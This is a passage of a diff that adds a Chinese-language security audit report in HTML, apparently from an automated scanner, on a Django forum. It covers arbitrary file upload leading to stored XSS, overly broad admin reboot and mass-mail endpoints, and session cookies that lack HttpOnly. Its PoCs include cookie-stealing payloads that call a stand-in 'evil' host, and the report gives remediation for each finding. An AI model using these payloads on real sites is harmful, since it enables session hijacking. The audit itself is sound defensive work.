+2) 上传后可直接以同源 URL 访问：`/ymedia/ydata/attachments/<topicid>-<userid>-<原名>`。
+3) 假设已登录，上传 .html 文件以制造存储型 XSS：
+```
+POST /ydata/uploadsf/1/ HTTP/1.1
+Cookie: sessionid=<lowpriv>
+Content-Type: multipart/form-data; boundary=---X
+
+---X\r\nContent-Disposition: form-data; name="single_file"; filename="pwn.html"\r\nContent-Type: text/html\r\n\r\n<script>fetch('//evil/'+document.cookie)</script>\r\n---X--
+```
+→ 落盘路径 /ymedia/ydata/attachments/1-<uid>-pwn.html，向目标用户发送该 URL 即可在 ylinux.org 源下执行脚本。
+4) /lab/uploadsf 无需登录即可上传任意文件（见 F-010）。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe 只读 GET 实测（上传目录可列）+ 代码审查（ydata/views.py、ylab/views.py、settings.py 的 MEDIA_URL）] 实测 GET /ymedia/ydata/attachments/ 返回 HTTP 200 且响应体为 `<h1>Index of ydata/attachments/</h1>` 列表（列出已上传文件名，证明上传目录以静态前缀对外且可枚举）；settings.py:74-75 确认 MEDIA_ROOT=PROJECT_ROOT+'/ymedia/' 与 MEDIA_URL='/ymedia/' 同源。代码侧确认 app/ydata/views.py:78 只做字符串拼接（无 basename/白名单），:41 仅校验大小，无扩展名/content-type 检查；app/ylab/views.py:24 无任何认证装饰器。因工具不允许 POST 上传，未实际执行上传。</div>
+          <div class="screenshot"><img src="evidence/http_probe_attachments_dirlist.txt" alt="http_probe 文本证据：/ymedia/ydata/attachments/ 目录索引（上传文件可直接枚举与访问）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/http_probe_attachments_dirlist.txt</p>'"><p>http_probe 文本证据：/ymedia/ydata/attachments/ 目录索引（上传文件可直接枚举与访问）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 上传文件名使用 uuid/secrets 生成并丢弃原始名（展示名单独入库并输出时转义）；用 os.path.basename + 白名单扩展名（并校验 content-type）；将上传目录移出静态服务路径（或禁止执行与目录列表），文件下载统一过带鉴权的视图；删除 /lab 上传视图。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-015</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.9)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>高危运维接口（reboot/群发邮件/全表刷新）仅用普通内容域权限 delete_catalog 保护，且 GET 可触发</h3>
+          <p class="summary">功能级授权粒度不足（ASVS V4.1.1）：最危险的运维接口全部以“内容域的目录删除权限” ydata.delete_catalog 为门槛，无独立的高危权限或 is_superuser 要求：app/admin/views.py:358 reboot（os.popen('whoami') → os.system('killall -u %s' % user) 杀进程）、:374 email_to_all（遍历 User.objects.all() 给全体用户发信）、:410 update_bbs（遍历所有 Catalog/Topic 回写 last_topic/last_post）、:431 push_news（推送邮件）。代码注释自认“先随便选个高级点的权限”（:357、:409）。同时 del_user:250 用不存在的权限名 'just_admin_can_delete' 依赖 has_perm 短路（仅 superuser 能过）。四者均不校验 request.method。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.9/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:C/C:L/I:H/A:H</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>High — 需要管理员/特权账户</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>High — 服务完全不可用</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 持有一个普通目录删除权限的用户即可重启/杀进程导致服务中断、向全体用户群发邮件、全表数据重写，权限边界远超出其业务需求；叠加无 CSRF、无方法限制，纯 GET 即可完成。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 权限门槛校验：app/admin/views.py:358、:374、:410、:431 四个视图全部标为 @permission_required('ydata.delete_catalog')，无任何 is_superuser / is_staff 判定，也无独立运维权限；代码注释自认“先随便选个高级点的权限”。
+2) 触发方式（纯 GET，无 CSRF token，无方法限制）：
+```
+GET /admin/reboot/ HTTP/1.1
+Cookie: sessionid=<持有 ydata.delete_catalog 的账户会话>
+```
+代码路径：permission_required 通过 → os.popen('whoami').read().strip() → os.system('killall -u <osuser>') → 当前用户所有进程（含 FastCGI）被杀。
+3) 其他同门槛接口：GET /admin/update_bbs/（全表回写）、GET /admin/push_news/（群发）、POST /admin/user/email2all/（遍历 User.objects.all() 取齐邮箱后 loop send_mail）。
+4) 叠加 CSRF（见 F-011）：管理员只要浏览到恶意页面就能被触发 /admin/reboot/。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（read_file 通读 app/admin/views.py 与 urls.py）] 已确认 app/admin/views.py:358 与 :410 均有 @permission_required('ydata.delete_catalog')（非 is_superuser），reboot 中 :362-363 为 `os.popen('whoami').read().strip()` + `os.system('killall -u %s' % user)`；email_to_all:390-396 遍历 User.objects.all() 发信；update_bbs:414-426 全表回写；四处均无 request.method 校验。未实际请求 /admin/reboot/（会杀掉服务进程，属破坏性操作，被工具保护规则拦截）。</div>
+          <div class="screenshot"><img src="evidence/admin_reboot_permission_code.txt" alt="read_file 原文证据：reboot/email_to_all/update_bbs/push_news 均以 @permission_required('ydata.delete_catalog') 为门槛" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/admin_reboot_permission_code.txt</p>'"><p>read_file 原文证据：reboot/email_to_all/update_bbs/push_news 均以 @permission_required('ydata.delete_catalog') 为门槛</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 为 reboot/update_bbs/push_news/email_to_all 定义独立高危权限（如 ydata.system_maintenance）或直接要求 request.user.is_superuser；删除 os.system('killall -u %s' % user) 的写法，改由受控运维流程完成；所有运维端点改为 @require_POST + CSRF 保护并记审计日志。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="misconfiguration" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-016</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.1)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">misconfiguration</span>
+          </div>
+          <h3>会话 Cookie 未加 HttpOnly、也未配置 Secure，XSS 可直接窃取会话 ID 接管账户</h3>
+          <p class="summary">会话令牌保护不足（ASVS V3.4.3 / V7.1.1）：app/sessions/middleware.py:37-41 的 response.set_cookie(...) 未传 httponly（Django 1.2 的 set_cookie 本身没有该参数），且 settings.py 全文未设置 SESSION_COOKIE_HTTPONLY / SESSION_COOKIE_SECURE（`secure=settings.SESSION_COOKIE_SECURE or None` 在未配置时传 None，即不带 Secure）。叠加已实测的反射型 XSS（F-001）与 markup='none' 无 safe_mode 的存储型 XSS，会话 ID 可被 document.cookie 直接读走。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.1/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> XSS 可直接读走会话 ID 并重放，实现无需口令的账户接管；缺失 Secure 标志则明文 HTTP 下会话 Cookie 也可被同网段嗅探。叠加会话完整性仅为 md5(pickle+硬编码 SECRET_KEY)（CWE-321），风险更高。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 代码路径：登录后（app/account/views.py:33 login(request, user)）请求进入 SessionMiddleware.process_response → :37-41 set_cookie(..., secure=settings.SESSION_COOKIE_SECURE or None)，**无 httponly 参数** → 响应头形如：
+```
+Set-Cookie: sessionid=<40位hex>; Path=/; expires=...
+```
+无 HttpOnly、无 Secure。
+2) 叠合已实测的反射型 XSS（F-001）：
+```
+http://<target>/account/register/%3Cscript%3Efetch('//evil/'%2Bdocument.cookie)%3C/script%3E/
+```
+脚本在站点源下执行，能读到 sessionid 并外发（若带 HttpOnly 则 document.cookie 为空）。
+3) 攻击者拿到 sessionid 后直接带着该 cookie 访问即可冒充受害者（无需口令）。
+4) 静态搜索：settings.py 全文无 SESSION_COOKIE_HTTPONLY / SESSION_COOKIE_SECURE 配置项。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（read_file 通读 app/sessions/middleware.py）+ http_probe 检查登录响应头] read_file 确认 app/sessions/middleware.py:37-41 的 set_cookie 调用未传 httponly（Django 1.2 签名亦无此参），secure=settings.SESSION_COOKIE_SECURE or None 在 settings 未配置时为 None（无 Secure 标志）。http_probe 实测 GET /account/login/ 返回 HTTP 200、content-type: text/html，未观察到 Set-Cookie 头（该视图靠 set_test_cookie 在后续响应才写 Cookie）。未执行登录后比对响应头（工具不允许 POST 登录）。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 升级 Django 并在 set_cookie 传 httponly=True（或直接改用 django.contrib.sessions 中间件）；显式设置 SESSION_COOKIE_HTTPONLY=True、SESSION_COOKIE_SECURE=True 并全站 HTTPS；登录后重新生成 session_key；将 SECRET_KEY 改为环境变量注入。</div>
+        </div>
+  </div>
+</div>
+
+<script>
+function filterCards(filter) {
+  document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+  event.target.classList.add('active');
+  document.querySelectorAll('.card').forEach(card => {
+    if (filter === 'all') { card.classList.remove('hidden'); return; }
+    const sev = card.dataset.severity;
+    const status = card.dataset.status;
+    if (filter === 'verified') { card.classList.toggle('hidden', status !== 'verified'); }
+    else if (filter === 'not_executed') { card.classList.toggle('hidden', status !== 'not_executed' && status !== 'unknown'); }
+    else { card.classList.toggle('hidden', sev !== filter); }
+  });
+}
+</script>
+</body>
+</html>
